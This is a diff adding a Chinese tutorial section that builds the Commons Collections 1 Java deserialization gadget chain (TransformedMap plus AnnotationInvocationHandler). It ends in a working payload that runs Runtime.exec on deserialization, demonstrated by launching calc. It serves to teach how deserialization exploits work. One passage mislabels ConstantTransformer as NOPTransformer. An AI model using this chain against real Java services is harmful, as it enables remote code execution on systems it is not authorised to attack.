@@ -741,5 +741,286 @@ createWriteMethodArguments.invoke(beanMap, test, runtime);
 
 > ![](img/26.png)
 
-BeanMap的分析暂时到这里，其实BeanMap根本没有实现Serialize接口，不过这对于我们理解反序列化漏洞利用原理有很大帮助
+BeanMap的分析暂时到这里，其实BeanMap根本没有实现Serialize接口，根本不可能利用，不过这对于我们理解反序列化漏洞利用原理有很大帮助
 
+回到CC1，我们重新选择正确的调用方法，CC1一般认为有两条调用链，这里我们选择TransformedMap.checkSetValue()
+
+```java
+protected Object checkSetValue(Object value) {
+    return valueTransformer.transform(value);
+}
+```
+
+看看有什么方法调用checkSetValue()，只有一处调用 org.apache.commons.collections.map.AbstractInputCheckedMapDecorator.MapEntry#setValue
+
+```java
+public Object setValue(Object value) {
+    value = parent.checkSetValue(value);
+    return entry.setValue(value);
+}
+```
+
+AbstractInputCheckedMapDecorator其实是TransformedMap的父类，而TransformedMap中并没有重写MapEntry，那么是否意味着，其实TransformedMap中也能够直接调用setValue()呢？
+
+TransformedMap的构造器权限为protected，可以通过静态方法decorate调用
+
+```java
+public static Map decorate(Map map, Transformer keyTransformer, Transformer valueTransformer) {
+    return new TransformedMap(map, keyTransformer, valueTransformer);
+}
+```
+
+编写一个简单调用逻辑，需要注意decorate的第三个参数valueTransformer不能为null，否则会返回一个原始map
+
+```java
+// 获取getRuntime()
+InvokerTransformer getRuntimeTransformer = new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null});
+
+Map<Object, Object> map = new HashMap<>();
+map.put("key", "value");
+Map transformedMap = TransformedMap.decorate(map, null, getRuntimeTransformer);
+Set<Map.Entry<Object, Object>> entries = transformedMap.entrySet();
+entries.forEach(e -> {
+    e.setValue(1);
+});
+```
+
+通过调试来看看具体执行的是哪一个setValue()
+
+> ![](img/27.png)
+
+可以看到，确实调用了AbstractInputCheckedMapDecorator的setValue()，并且在执行完成后抛出了FunctorException异常
+
+> ![](img/28.png)
+
+异常出现的根本原因是我们向Entry中插入了一个Integer类型，setValue()调用checkSetValue()，checkSetValue()又调用transform()，transform()的参数就是我们通过setValue()设置的Integer，而Integer中不存在一个名为getDeclaredMethod的方法，最终导致异常
+
+那么如果我们传入一个Runtime.class，是否就能获取到getRuntime方法了呢？
+
+```java
+InvokerTransformer getRuntimeTransformer = new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null});
+Map<Object, Object> map = new HashMap<>();
+map.put("key", "value");
+Map transformedMap = TransformedMap.decorate(map, null, getRuntimeTransformer);
+Set<Map.Entry<Object, Object>> entries = transformedMap.entrySet();
+entries.forEach(e -> {
+    e.setValue(Runtime.class);
+    if (e.getValue() instanceof Method)
+        System.out.println("getDeclaredMethod invoked!");
+});
+```
+
+> ![](img/29.png)
+
+目前执行链已经基本建立，剩下就是寻找从readObject()到setValue()的触发链，我们查找setValue()的用法，看看有没有哪个readObject()直接调用setValue()
+
+> ![](img/30.png)
+
+最终发现，在sun.reflect.annotation.AnnotationInvocationHandler的readObject()中调用了setValue
+
+```java
+private void readObject(java.io.ObjectInputStream s)
+    throws java.io.IOException, ClassNotFoundException {
+    s.defaultReadObject();
+
+    // Check to make sure that types have not evolved incompatibly
+
+    AnnotationType annotationType = null;
+    try {
+        annotationType = AnnotationType.getInstance(type);
+    } catch(IllegalArgumentException e) {
+        // Class is no longer an annotation type; time to punch out
+        throw new java.io.InvalidObjectException("Non-annotation type in annotation serial stream");
+    }
+
+    Map<String, Class<?>> memberTypes = annotationType.memberTypes();
+
+    // If there are annotation members without values, that
+    // situation is handled by the invoke method.
+    for (Map.Entry<String, Object> memberValue : memberValues.entrySet()) {
+        String name = memberValue.getKey();
+        Class<?> memberType = memberTypes.get(name);
+        if (memberType != null) {  // i.e. member still exists
+            Object value = memberValue.getValue();
+            if (!(memberType.isInstance(value) ||
+                  value instanceof ExceptionProxy)) {
+                memberValue.setValue(
+                    new AnnotationTypeMismatchExceptionProxy(
+                        value.getClass() + "[" + value + "]").setMember(
+                            annotationType.members().get(name)));
+            }
+        }
+    }
+}
+```
+
+第26行调用自己属性memberValue的setValue()方法。memberValue在AnnotationInvocationHandler的有参构造器中，所以memberValue完全可控
+
+```java
+AnnotationInvocationHandler(Class<? extends Annotation> type, Map<String, Object> memberValues) {
+    Class<?>[] superInterfaces = type.getInterfaces();
+    if (!type.isAnnotation() ||
+        superInterfaces.length != 1 ||
+        superInterfaces[0] != java.lang.annotation.Annotation.class)
+        throw new AnnotationFormatError("Attempt to create proxy for a non-annotation type.");
+    this.type = type;
+    this.memberValues = memberValues;
+}
+```
+
+我们来尝试构造一个AnnotationInvocationHandler，并向构造器中传入一个TransformedMap。由于AnnotationInvocationHandler是default权限，只能通过反射来获取
+
+```java
+InvokerTransformer getRuntimeTransformer = new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null});
+Map<Object, Object> map = new HashMap<>();
+map.put("key", "value");
+Map transformedMap = TransformedMap.decorate(map, null, getRuntimeTransformer);
+Class<?> aClass = Class.forName("sun.reflect.annotation.AnnotationInvocationHandler");
+Constructor<?> declaredConstructor = aClass.getDeclaredConstructor(Class.class, Map.class);
+declaredConstructor.setAccessible(true);
+Object o = declaredConstructor.newInstance(Override.class, transformedMap);
+```
+
+> ![](img/31.png)
+
+获取成功，理论上来说，对o进行反序列化就能够触发调用链了，测试一下
+
+```java
+serialize(o, "o.ser");
+deserialize("o.ser");
+```
+
+> ![](img/32.png)
+
+似乎什么都没有发生，这其实是因为在AnnotationInvocationHandler.readObject()中，调用memberValue.setValue()是有条件的，而且memberValue.setValue()默认存在一个参数
+
+```java
+if (memberType != null) {  // i.e. member still exists
+    Object value = memberValue.getValue();
+    if (!(memberType.isInstance(value) ||
+          value instanceof ExceptionProxy)) {
+        memberValue.setValue(
+            new AnnotationTypeMismatchExceptionProxy(
+                value.getClass() + "[" + value + "]").setMember(
+                    annotationType.members().get(name)));
+    }
+}
+```
+
+先来试着满足两个if，第一个if为true的条件是memberType不为null，第二个if为true的条件是memberType.isInstance(value)返回false。value来自memberValue.getValue()，也就是我们传入的TransformedMap的Entry的value，进一步分析一下isInstance()方法
+
+```java
+public native boolean isInstance(Object obj);
+```
+
+这是一个jdk本地方法，由C编写，大致作用是判断obj是否是当前所在类的实例。简单来说，反序列化时，当前类为memberType，memberType的定义如下
+
+```java
+AnnotationType annotationType = null;
+annotationType = AnnotationType.getInstance(type);
+Map<String, Class<?>> memberTypes = annotationType.memberTypes();
+Class<?> memberType = memberTypes.get(name);
+```
+
+type是构造器传入的第一个参数，参数类型是注解类；然后利用AnnotationType的getInstance()方法获取注解类的AnnotationType实例，再调用AnnotationType实例的memberTypes()获取注解类中的成员属性，并封装为一个Map，在每次遍历时，取出一个成员属性
+
+例如我们刚才传入的Override注解，先看看定义
+
+```java
+@Target(ElementType.METHOD)
+@Retention(RetentionPolicy.SOURCE)
+public @interface Override {
+}
+```
+
+Override中并没有任何成员属性，所以理论上来说其memberTypes为null，调试验证一下
+
+> ![](img/33.png)
+
+验证通过。所以如果使用Override注解，第一个if就退出了。不过Java中带有属性的注解有很多，例如元注解Target
+
+```java
+@Documented
+@Retention(RetentionPolicy.RUNTIME)
+@Target(ElementType.ANNOTATION_TYPE)
+public @interface Target {
+    /**
+     * Returns an array of the kinds of elements an annotation type
+     * can be applied to.
+     * @return an array of the kinds of elements an annotation type
+     * can be applied to
+     */
+    ElementType[] value();
+}
+```
+
+Target的作用是标注注解的使用范围，这里就不额外介绍了。Target带有一个value属性，我们将Override改写为Target，不过还没有结束；memberType来自memberTypes.get(name)，name是Entry的Key，我们传入的Key是字符串`"Key"`，但memberTypes，也就是Target的成员属性名为`"value"`，所以第一个if仍然不通过
+
+> ![](img/34.png)
+
+需要将插入的Entry的Key更改为字符串`"value"`才行
+
+> ![](img/35.png)
+
+其实这里第二个if也满足了，目前memberType的类型为Class，但value的类型为String，一定会返回false，从而执行memberValue.setValue()
+
+> ![](img/36.png)
+
+> ![](img/37.png)
+
+从执行结果也能看出transform()成功被调用了，抛出异常是因为在AnnotationTypeMismatchExceptionProxy类中不存在getDeclaredMethod方法。下一步就是更改setValue()的参数为我们想要的参数
+
+在Transform的实现类中，存在一个特殊的实现类NOPTransformer，不管接收什么输入，只返回构造器传入的值
+
+```java
+public ConstantTransformer(Object constantToReturn) {
+    super();
+    iConstant = constantToReturn;
+}
+
+public Object transform(Object input) {
+    return iConstant;
+}
+```
+
+Transform还有一个实现类ChainedTransformer，它的transform方法可以将多个transformer链式调用，前一个transform的返回值就是后一个transform的参数
+
+```java
+public Object transform(Object object) {
+    for (int i = 0; i < iTransformers.length; i++) {
+        object = iTransformers[i].transform(object);
+    }
+    return object;
+}
+```
+
+配合这两个特殊的Transform，就可以绕过AnnotationTypeMismatchExceptionProxy的限制，构建一个ConstantTransformer，传入Runtime.class，然后插入为ChainedTransformer的第一个Transform，后续的Transform分别是getRuntime、invoke以及exec
+
+```java
+Map<Object, Object> map = new HashMap<>();
+map.put("value", "value");
+Map transformedMap = TransformedMap.decorate(map, null, new ChainedTransformer(new Transformer[]{
+        new ConstantTransformer(Runtime.class),
+        new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null}),
+        new InvokerTransformer("invoke", new Class[]{Object.class, Object[].class}, new Object[]{null, null}),
+        new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"})
+}));
+Class<?> aClass = Class.forName("sun.reflect.annotation.AnnotationInvocationHandler");
+Constructor<?> declaredConstructor = aClass.getDeclaredConstructor(Class.class, Map.class);
+declaredConstructor.setAccessible(true);
+Object o = declaredConstructor.newInstance(Target.class, transformedMap);
+serialize(o, "o.ser");
+deserialize("o.ser");
+```
+
+来梳理一下调用链。反序列化后，首先调用AnnotationInvocationHandler的readObject()，一路执行到memberValue.setValue()，传入的参数是new AnnotationTypeMismatchExceptionProxy()
+
+在AbstractInputCheckedMapDecorator$MapEntry中执行setValue(new AnnotationTypeMismatchExceptionProxy())，又调用了TransformedMap#checkSetValue(new AnnotationTypeMismatchExceptionProxy())
+
+然后调用TransformedMap.valueTransformer#transform(new AnnotationTypeMismatchExceptionProxy())，也就是执行ChainedTransformer的第一个Transformer的transform方法
+
+new ConstantTransformer(Runtime.class).tranform(new AnnotationTypeMismatchExceptionProxy())返回Runtime.class，于是Runtime.class作为参数传入第二个Transformer的transform方法，执行new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null}).transform(Runtime.class)
+
+方法返回一个Method，具体的方法签名是Runtime#getRuntime，再作为参数传入第三个Transform。new InvokerTransformer("invoke", new Class[]{Object.class, Object[].class}, new Object[]{null, null}).tranform(Runtime#getRuntime)返回Runtime实例，并作为参数传给第四个Transformer。new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"}).tranform(Runtime)执行Runtime#exec("calc")，最终调起系统计算器
+
+> ![](img/38.png)
